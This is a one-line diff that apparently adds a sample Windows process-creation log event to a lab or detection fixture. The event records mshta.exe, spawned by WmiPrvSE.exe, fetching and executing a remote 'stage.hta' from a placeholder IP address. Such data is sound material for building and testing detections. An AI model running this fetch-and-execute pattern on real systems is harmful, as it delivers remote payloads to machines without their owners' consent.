@@ -1,0 +1,1 @@
+{"UtcTime": "2026-11-20T09:11:12Z", "Image": "C:\\Windows\\System32\\mshta.exe", "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe", "CommandLine": "mshta.exe http://198.51.100.23/stage.hta", "User": "NT230LAB\\student"}
